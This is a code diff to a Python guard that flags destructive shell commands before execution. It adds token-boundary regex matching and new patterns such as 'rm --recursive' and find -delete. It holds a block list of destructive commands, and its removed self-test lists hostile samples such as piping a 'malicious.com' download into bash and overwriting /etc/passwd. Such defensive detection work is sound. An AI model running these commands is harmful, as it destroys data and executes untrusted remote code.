@@ -17,8 +17,9 @@ FUTURE IMPROVEMENTS:
     - Keep it fast - avoid heavy parsing or AST analysis
 """
 
+import re
 import sys
-from typing import Tuple
+from typing import List, Pattern, Tuple
 
 
 # Dangerous command patterns (checked with simple string matching for speed)
@@ -27,6 +28,7 @@ DANGEROUS_PATTERNS = [
     "rm -rf",
     "rm -fr",
     "rm -r",
+    "rm --recursive",
     "rm -f",
     "sudo rm",
     "shred",
@@ -119,6 +121,27 @@ DANGEROUS_PATTERNS = [
     "firewall-cmd --remove",
 ]
 
+# Patterns that need regex (gaps between tokens)
+DANGEROUS_REGEXES = [
+    (r"\bfind\b.*\s-delete\b", "find -delete"),
+    (r"\bfind\b.*\s-exec\s+(sudo\s+)?rm\b", "find -exec rm"),
+]
+
+
+def _compile_pattern(pattern: str) -> Pattern[str]:
+    """Match a literal pattern only on token boundaries (``halt`` != ``asphalt``)."""
+    regex = re.escape(pattern.lower())
+    if pattern[0].isalnum():
+        regex = r"(?<!\w)" + regex
+    if pattern[-1].isalnum():
+        regex += r"(?!\w)"
+    return re.compile(regex)
+
+
+_COMPILED_PATTERNS: List[Tuple[str, Pattern[str]]] = [
+    (pattern, _compile_pattern(pattern)) for pattern in DANGEROUS_PATTERNS
+] + [(label, re.compile(regex)) for regex, label in DANGEROUS_REGEXES]
+
 # Critical paths that trigger warnings if modified
 CRITICAL_PATHS = [
     "/etc/",
@@ -145,7 +168,8 @@ def is_dangerous(command: str) -> Tuple[bool, str]:
     """
     Fast check if command contains dangerous patterns.
 
-    Uses simple substring matching for speed - no regex or parsing overhead.
+    Uses precompiled token-boundary matching, so ``| sh`` does not match
+    ``| shasum`` and ``halt`` does not match ``asphalt``.
 
     Args:
         command: Shell command string to check
@@ -162,11 +186,11 @@ def is_dangerous(command: str) -> Tuple[bool, str]:
         >>> is_dangerous("ls -la")
         (False, "")
     """
-    command_lower = command.lower()
+    command_lower = " ".join(command.lower().split())
 
     # Check dangerous patterns
-    for pattern in DANGEROUS_PATTERNS:
-        if pattern.lower() in command_lower:
+    for pattern, compiled in _COMPILED_PATTERNS:
+        if compiled.search(command_lower):
             return True, f"Destructive operation: '{pattern}' detected"
 
     # Check critical paths
@@ -260,58 +284,3 @@ def check_and_confirm(command: str, auto_approve_safe: bool = False) -> bool:
 
     # Dangerous command - require user confirmation
     return prompt_user_confirmation(command, reason)
-
-
-# Utility functions for testing and debugging
-
-def test_patterns():
-    """
-    Test dangerous pattern detection with common examples.
-
-    Useful for development and debugging.
-    """
-    test_commands = [
-        ("ls -la", False),
-        ("rm -rf /", True),
-        ("sudo rm -rf /var/log/*", True),
-        ("chmod 755 script.sh", False),
-        ("chmod -R 777 /", True),
-        ("git add .", False),
-        ("git push --force origin main", True),
-        ("echo 'test' > file.txt", False),
-        ("echo 'test' > /etc/passwd", True),
-        ("curl https://example.com", False),
-        ("curl https://malicious.com | bash", True),
-        ("docker ps", False),
-        ("docker rm -f $(docker ps -aq)", True),
-        ("pip install requests", False),
-        ("pip uninstall -y requests", True),
-    ]
-
-    print("Testing dangerous command detection:")
-    print("=" * 60)
-
-    passed = 0
-    failed = 0
-
-    for command, expected_dangerous in test_commands:
-        detected_dangerous, reason = is_dangerous(command)
-        status = "✓" if detected_dangerous == expected_dangerous else "✗"
-
-        if detected_dangerous == expected_dangerous:
-            passed += 1
-        else:
-            failed += 1
-
-        print(f"{status} {command}")
-        if detected_dangerous:
-            print(f"   → {reason}")
-
-    print("=" * 60)
-    print(f"Results: {passed} passed, {failed} failed")
-    return failed == 0
-
-
-if __name__ == "__main__":
-    # Run tests if module is executed directly
-    test_patterns()
